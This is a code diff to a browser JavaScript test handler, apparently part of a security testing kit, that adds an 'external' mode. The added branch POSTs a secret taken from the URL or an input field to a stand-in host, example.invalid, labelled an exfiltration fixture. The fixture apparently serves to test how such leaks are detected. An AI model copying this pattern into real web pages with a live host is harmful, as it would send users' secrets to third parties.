@@ -8,8 +8,13 @@ document.querySelector('#run-case').addEventListener('click', async () => {
   evidence.dataset.state = 'running'
   evidence.textContent = 'Running…'
   try {
-    await fetch(new URL(location.pathname + '?ptk=' + encodeURIComponent(input.value), location.href).href, { method: 'POST', body: input.value });
-    evidence.textContent = 'Value sent in request body';
+    if (new URLSearchParams(location.search).get('mode') === 'external') { const params = new URLSearchParams(location.search);
+    const secret = params.get('secret') || input.value;
+    const target = new URL('https://example.invalid/ptk-exfil-fixture');
+    try { await fetch(target.href, { method: 'POST', body: secret }); } catch (_) {}
+    output.textContent = secret;
+    evidence.textContent = 'Selected synthetic secret reached the external request API'; } else { await fetch(new URL(location.pathname + '?ptk=' + encodeURIComponent(input.value), location.href).href, { method: 'POST', body: input.value });
+    evidence.textContent = 'Value sent in request body'; }
     evidence.dataset.state = 'complete'
   } catch (error) {
     evidence.dataset.state = 'boundary'
